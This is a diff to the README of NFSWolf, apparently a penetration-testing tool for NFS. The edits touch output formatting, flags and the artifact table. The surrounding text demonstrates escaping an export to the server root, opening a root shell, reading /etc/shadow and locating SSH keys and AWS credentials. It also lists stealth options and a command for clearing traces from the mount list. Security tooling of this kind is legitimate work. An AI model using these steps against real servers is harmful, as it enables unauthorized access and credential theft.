@@ -33,7 +33,7 @@ $ nfswolf scan 192.168.1.0/24
 │ 192.168.1.10 │ yes  │ 2         │ yes   │ 2         │
 │ 192.168.1.22 │ yes  │ 1         │ --    │ --        │
 ╰──────────────┴──────┴───────────┴───────┴───────────╯
-[*] Done in 3.2s -- 254 host(s) scanned, 2 with NFS
+[*] Done in 3.20s  --  254 host(s) scanned, 2 with NFS
 
 $ nfswolf escape --fast 192.168.1.10:/srv/nfs
 [*] Escaping 192.168.1.10 (fast mode)
@@ -41,12 +41,15 @@ $ nfswolf escape --fast 192.168.1.10:/srv/nfs
 [*] 38 candidates constructed (deduped from 47)
 [*] 1 tree-top(s) confirmed
 
+  Exports discovered:
+    /srv/nfs                       [operator]
+
   Seeds acquired: 1 unique handles
   Candidates constructed: 38 (deduped from 47)
   Tree-tops confirmed: 1 (filtered 0 known export boundaries)
 
   Results:
-    [OS-ESCAPE]  inode 2 gen=0 (ext2/3/4, JFS)  via MOUNT v3 /srv/nfs   [v3]  no_root_squash,rw
+    [OS-ESCAPE]  inode 2 gen=0 (ext2/3/4, JFS)  via MOUNT v3 /srv/nfs   [v3]  uid=1000  no_root_squash,rw
          handle: 0100070001000200000000000000000000000002ffffffff
          ext4 inode 2 gen-based handle; ...
          rootfs dirs: bin, dev, etc, proc, sys, usr, var (score: 65)
@@ -54,8 +57,8 @@ $ nfswolf escape --fast 192.168.1.10:/srv/nfs
   1 handle(s) found from 1 seeds. 1 confirmed server rootfs.
 
   Next steps: Copy the handle above and use it with:
-    nfswolf shell 192.168.1.10 --handle 0100070001000200000000000000000000000002ffffffff
-    nfswolf mount 192.168.1.10 /mnt/escape --handle 0100070001000200000000000000000000000002ffffffff
+    nfswolf shell 192.168.1.10 --handle 0100070001000200000000000000000000000002ffffffff --uid 1000 --gid 1000
+    nfswolf mount 192.168.1.10 --handle 0100070001000200000000000000000000000002ffffffff --uid 1000 --gid 1000 /mnt/escape
 
 $ nfswolf shell 192.168.1.10 \
     --handle 0100070001000200000000000000000000000002ffffffff --uid 0
@@ -63,18 +66,19 @@ nfswolf@192.168.1.10:/ uid=0 gid=0> cat /etc/shadow
 root:$y$j9T$8kQx...:19874:0:99999:7:::
 daemon:*:19874:0:99999:7:::
 
-nfswolf@192.168.1.10:/ uid=0 gid=0> suid-scan /
+nfswolf@192.168.1.10:/ uid=0 gid=0> suid-scan
 [*] scanning for SUID/SGID binaries...
 [!] SUID 4755  uid=0  /usr/bin/sudo
 [!] SUID 4755  uid=0  /usr/bin/passwd
 [!] SUID 4755  uid=0  /usr/bin/pkexec
 
-nfswolf@192.168.1.10:/ uid=0 gid=0> secrets-scan /home
+nfswolf@192.168.1.10:/ uid=0 gid=0> cd /home
+nfswolf@192.168.1.10:/home uid=0 gid=0> secrets-scan
 [*] scanning for secrets and credentials...
 [!] potential secret: /home/admin/.ssh/id_rsa  (1675 bytes  0600)
 [!] potential secret: /home/admin/.aws/credentials  (234 bytes  0600)
 [!] potential secret: /home/deploy/.env  (512 bytes  0644)
-```text
+```
 
 The export was chrooted to `/srv/nfs`. NFSWolf constructed a file handle pointing at inode 2 (the ext4 filesystem root), bypassing the export boundary entirely. From there, the full filesystem is accessible -- `/etc/shadow`, suid binaries, SSH keys, everything.
 
@@ -90,7 +94,7 @@ cargo install nfswolf
 
 # Or from source:
 git clone https://github.com/StrongWind1/NFSWolf && cd NFSWolf && make release
-```text
+```
 
 <details>
 <summary><strong>All artifacts and verification</strong></summary>
@@ -104,7 +108,7 @@ Download from the [Releases page](https://github.com/StrongWind1/NFSWolf/release
 | `nfswolf-linux-x86_64` | musl, static | **no** | Zero-dependency binary, runs on any Linux kernel (Alpine, distroless, CI runners) |
 | `nfswolf-linux-x86_64-full` | glibc, dynamic | **yes** | `nfswolf mount` (FUSE). Requires libfuse3 on the host |
 | `nfswolf-linux-arm64`, `-arm64-full` | same split on ARM64 | same split | Same trade-off on ARM64 |
-| `nfswolf-macos-universal`, `-arm64`, `-x86_64` | macOS | macFUSE required | Install [macFUSE](https://osxfuse.github.io/) separately for `mount` |
+| `nfswolf-macos-universal`, `-arm64`, `-x86_64` | macOS | **no** | Built without FUSE; for `mount`, install [macFUSE](https://osxfuse.github.io/) and build from source |
 | `nfswolf-windows-x86_64-msvc.exe`, `-gnu.exe`, `-arm64-msvc.exe` | Windows | **no** | FUSE is Linux / macOS only |
 
 ```sh
@@ -117,7 +121,7 @@ cosign verify-blob \
   --certificate-oidc-issuer "https://token.actions.githubusercontent.com" \
   --signature SHA256SUMS.sig \
   SHA256SUMS
-```text
+```
 
 </details>
 
@@ -179,7 +183,7 @@ nfswolf brute-handle 192.168.1.10:/srv/nfs --mask "01000700????????0000000000000
 
 # Stealth: 200ms delay + 50ms jitter between RPCs, through a SOCKS5 proxy:
 nfswolf analyze 192.168.1.10 --delay 200 --jitter 50 --proxy 127.0.0.1:1080
-```text
+```
 
 ## Subcommands
 
@@ -195,7 +199,7 @@ nfswolf analyze 192.168.1.10 --delay 200 --jitter 50 --proxy 127.0.0.1:1080
 | Stealth | `clean` | Remove your mount-list entries (UMNTALL, then a looped UMNT over MOUNT v3/v1). `--list` shows the mount list |
 | Utilities | `convert` | Render analysis results to HTML / JSON / CSV / Markdown / text / console |
 | Utilities | `decode` | Offline file handle decoder with OS/FS fingerprint and security assessment |
-| Utilities | `completions` | Shell completions for bash, zsh, fish, PowerShell |
+| Utilities | `completions` | Shell completions for bash, zsh, fish, elvish, PowerShell |
 
 <details>
 <summary><strong>Global flags</strong></summary>
@@ -220,7 +224,7 @@ nfswolf analyze 192.168.1.10 --delay 200 --jitter 50 --proxy 127.0.0.1:1080
 --no-color               Strip ANSI colors
 -q / --quiet             Suppress status banners and rerun hints
 -v / -vv / -vvv          Verbosity (info / debug / trace)
-```text
+```
 
 </details>
 
@@ -267,8 +271,8 @@ Conventional commit messages (`feat:`, `fix:`, `docs:`). 900+ tests across 8 wor
 ```sh
 make hooks        # install the repo pre-commit hook
 make dev          # debug build, fast iteration
-make check-all    # full gate: fmt, lint, audit, check, test, doc, hygiene
-```text
+make check-all    # full gate: fmt, lint, audit, check, test, doc, hygiene, machete
+```
 
 </details>
 
